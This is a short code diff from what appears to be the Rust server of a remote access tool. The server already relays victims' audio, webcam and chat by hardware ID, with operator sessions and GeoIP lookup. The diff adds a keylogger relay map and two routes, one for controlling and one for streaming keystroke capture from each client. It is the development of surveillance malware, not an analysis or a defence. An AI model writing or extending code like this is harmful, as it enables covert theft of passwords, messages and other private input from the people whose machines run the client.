@@ -299,6 +299,7 @@ async fn main() -> Result<()> {
         audio_relays: Arc::new(dashmap::DashMap::new()),
         webcam_relays: Arc::new(dashmap::DashMap::new()),
         chat_relays: Arc::new(dashmap::DashMap::new()),
+        keylogger_relays: Arc::new(dashmap::DashMap::new()),
         operator_sessions: Arc::new(dashmap::DashMap::new()),
         active_clients: Arc::new(dashmap::DashMap::new()),
         geoip_city,
@@ -406,6 +407,14 @@ async fn main() -> Result<()> {
             .route(
                 "/api/clients/:hwid/chat/ws",
                 get(routes::chat::chat_ws),
+            )
+            .route(
+                "/api/clients/:hwid/keylogger",
+                post(routes::keylogger::keylogger_action),
+            )
+            .route(
+                "/api/clients/:hwid/keylogger/ws",
+                get(routes::keylogger::keylogger_ws),
             )
             .route(
                 "/api/clients/:hwid/openurl",
